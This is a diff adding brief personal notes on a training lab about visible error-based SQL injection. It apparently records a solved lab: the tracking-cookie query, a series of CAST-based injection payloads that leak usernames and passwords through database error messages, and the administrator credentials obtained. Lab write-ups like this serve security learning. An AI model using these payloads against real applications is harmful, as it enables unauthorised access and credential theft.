@@ -1,0 +1,23 @@
+Lab: Visible error-based SQL injection
+
+Goal :
+Exploit SQL injection to retrive the admin user's credentials from the users table and log in into their account
+
+Analysis :
+
+select trackingId from trackingIdTable whee trackingId= 'uYSLKCuvekNXpgs1'
+
+SQL SELECT * FROM tracking WHERE id = 'uYSLKCuvekNXpgs1'--'. Expected  char
+
+CAST()
+
+uYSLKCuvekNXpgs1' AND CAST((SELECT 1) as int)--
+
+uYSLKCuvekNXpgs1' AND 1=CAST((SELECT username from users) as int)--
+
+' AND 1=CAST((SELECT username from users LIMIT 1) as int)--
+
+' AND 1=CAST((SELECT password from users LIMIT 1) as int)--
+
+username= administrator
+password= 5fo16juli2px6igm7u4v
